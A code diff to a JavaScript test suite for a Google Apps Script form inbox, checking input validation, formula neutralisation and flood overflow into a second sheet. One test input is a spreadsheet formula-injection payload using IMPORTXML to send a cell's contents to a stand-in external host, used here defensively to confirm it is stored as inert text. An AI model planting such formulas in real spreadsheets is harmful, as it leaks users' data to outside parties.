@@ -9,23 +9,24 @@ import { chromium } from 'playwright'
 const site = process.env.PORTFOLIO_URL ?? 'http://localhost:3000'
 const source = await readFile(new URL('./submit-inbox.gs', import.meta.url), 'utf8')
 function inbox() {
-  const rows = [], memory = {}
-  const sheet = { getLastRow: () => rows.length, appendRow: row => rows.push([...row]) }
+  const tab = rows => ({ getLastRow: () => rows.length, appendRow: row => rows.push([...row]) })
+  const rows = [], overflow = [], memory = {}, tabs = [tab(rows)]
+  const book = { getSheets: () => tabs, getSheetByName: () => tabs[1] ?? null, insertSheet: (_, at) => tabs[at] = tab(overflow) }
   const script = vm.createContext({
     console: { error() {} },
     ContentService: { MimeType: { JSON: 'json' }, createTextOutput: text => ({ setMimeType: () => text }) },
     LockService: { getScriptLock: () => ({ waitLock() {}, releaseLock() {} }) },
     PropertiesService: { getScriptProperties: () => ({ getProperty: key => memory[key] ?? null, setProperty: (key, value) => { memory[key] = value } }) },
-    SpreadsheetApp: { getActiveSpreadsheet: () => ({ getSheets: () => [sheet] }) },
+    SpreadsheetApp: { getActiveSpreadsheet: () => book },
     Utilities: { formatDate: () => '2026-12-28' },
   })
   vm.runInContext(source, script)
   const post = contents => script.doPost({ postData: { contents } })
-  return { rows, post, sends: entry => JSON.parse(post(JSON.stringify({ text: 'hi', theme: 'dark', data: 'abc', ...entry }))).ok }
+  return { rows, overflow, post, sends: entry => JSON.parse(post(JSON.stringify({ text: 'hi', theme: 'dark', data: 'abc', ...entry }))).ok }
 }
 
 test('the inbox only takes entries, and never runs one as a formula', () => {
-  const { rows, sends, post } = inbox()
+  const { rows, overflow, sends, post } = inbox()
   assert.ok(sends({ text: '=IMPORTXML("https://x.test/?"&B2)' }))
   assert.deepEqual(rows[1], ['2026-12-28', '\'=IMPORTXML("https://x.test/?"&B2)', 'https://defne.io/word2visual#poem-dark=abc'])
   for (const bad of [{ text: ' ' }, { text: '\u200b\u{e0041}' }, { text: 5 }, { text: 'a'.repeat(1001) }, { theme: 'x"' }, { data: '"&B2' }, { data: 'a'.repeat(20001) }]) assert.equal(sends(bad), false)
@@ -34,8 +35,13 @@ test('the inbox only takes entries, and never runs one as a formula', () => {
   assert.ok(sends({ text: 'h\u{e0041}i\u202e ❤️👩‍💻' }))
   assert.equal(rows[2][1], "'hi ❤️👩‍💻")
   assert.equal(rows.length, 3)
+  // a flood fills the first tab, and somebody else's entry is still kept
   for (let i = 0; i < 400; i++) sends({})
   assert.equal(rows.length, 301)
+  assert.ok(sends({ text: 'a real one' }))
+  assert.equal(overflow.at(-1)[1], "'a real one")
+  for (let i = 0; i < 5000; i++) sends({})
+  assert.equal(rows.length + overflow.length, 5002)
 })
 
 test('an entry is sent once, and its link plays it back', { timeout: 90_000 }, async t => {
